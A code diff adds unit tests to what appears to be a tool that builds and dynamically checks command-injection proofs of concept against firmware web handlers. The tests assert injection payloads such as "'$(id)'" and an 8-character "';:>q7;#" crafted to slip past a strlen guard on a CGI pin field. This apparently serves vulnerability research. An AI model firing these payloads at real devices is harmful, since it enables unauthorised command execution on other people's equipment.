@@ -122,6 +122,24 @@ class TestPocBuild(unittest.TestCase):
         requests = poc_build.build_requests(adapted, port=80, cmd="id")
         self.assertTrue(any("'$(id)'" in request["value"] for request in requests))
 
+    def test_exact_length_guard_emits_short_marker_payload(self):
+        guarded = chain(sink="system", category="ci")
+        guarded["guard"] = (
+            "if (v4 && strlen(v4) == 8) { sprintf(v22, "
+            "\"wpatalk ath0 'configme pin=%s clean'\", v4); }"
+        )
+        adapted = poc_build.adapt_chain(guarded, "formX")
+        hints = poc_build.guard_hints(adapted)
+        self.assertEqual(hints["exact_length"], 8)
+        self.assertTrue(hints["single_quoted"])
+        requests = poc_build.build_requests(
+            adapted, {"uri": "/apc_client_pin.cgi"}, port=80,
+            cmd="echo x>mnormal", short_marker="q7")
+        first = requests[0]
+        self.assertEqual(first["value"], "';:>q7;#")
+        self.assertEqual(len(first["value"]), 8)
+        self.assertEqual(first["short_marker"], "q7")
+
     def test_companion_fields_are_added_to_form_body(self):
         adapted = poc_build.adapt_chain(
             chain(sink="system", category="cmdi"), "formX")
@@ -430,6 +448,29 @@ class TestRunner(unittest.TestCase):
         self.assertEqual(item["verdict"], "dynamic_confirmed")
         self.assertEqual(item["rows"][-1]["result"]["status"], "exec-confirmed")
         self.assertEqual(item["rows"][-1]["result"]["effect"], "pwned")
+
+    def test_exact_length_payload_uses_short_marker_search(self):
+        effect = self.folder / "q7"
+        guarded = chain(sink="system", category="ci")
+        guarded["guard"] = (
+            "if (v4 && strlen(v4) == 8) { sprintf(v22, "
+            "\"wpatalk ath0 'configme pin=%s clean'\", v4); }"
+        )
+        with patch.object(dynamic_runner, "find_runtime", return_value=self.runtime()), \
+                patch.object(dynamic_runner, "ServiceSession", FakeSession):
+            FakeSession.start_ok, FakeSession.control, FakeSession.effect = True, "no-crash", str(effect)
+            result = dynamic_runner.run_queue(
+                self.report(chain_value=guarded), str(self.binary),
+                rootfs=str(self.folder), cmd="id", check="mnormal12345",
+                check_search=True, short_check="q7", log=lambda *_: None)
+        item = result["results"][0]
+        row = item["rows"][-1]
+        self.assertEqual(item["verdict"], "dynamic_confirmed")
+        self.assertEqual(row["result"]["status"], "exec-confirmed")
+        self.assertEqual(row["result"]["effect"], "pwned")
+        self.assertEqual(row["req"]["short_marker"], "q7")
+        self.assertEqual(len(row["req"]["value"]), 8)
+        self.assertEqual(result["measurements"]["short_check"], "q7")
 
     def test_cmdi_sink_category_is_executable(self):
         effect = self.folder / "pwned_cmdi"
